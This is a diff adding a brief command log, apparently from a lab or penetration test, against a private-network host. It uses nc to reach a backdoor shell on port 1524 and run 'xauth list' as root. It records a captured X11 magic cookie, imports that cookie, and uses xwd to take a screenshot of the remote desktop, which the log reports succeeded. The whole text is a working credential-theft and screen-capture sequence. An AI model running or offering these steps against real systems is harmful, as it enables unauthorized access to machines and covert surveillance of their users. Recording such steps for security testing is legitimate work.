@@ -1,0 +1,7 @@
+Command sequence:
+1. printf "HOME=/root xauth list\n" | nc 192.168.100.227 1524   # captured MIT-MAGIC-COOKIE value 4c0b5b67969132bfff1f8a225574d666
+2. xauth -f logs/Xauthority_20260304_local add 192.168.100.227:0 MIT-MAGIC-COOKIE-1 4c0b5b67969132bfff1f8a225574d666
+3. XAUTHORITY=logs/Xauthority_20260304_local xwd -root -silent -screen -display 192.168.100.227:0 -out assets/x11_desktop_20260304.xwd
+4. convert assets/x11_desktop_20260304.xwd assets/x11_desktop_20260304.png
+Result: Clean screenshot of the remote :0 X11 desktop saved as assets/x11_desktop_20260304.png (raw XWD kept for reference).
+Timestamp: 2026-03-04 05:08.
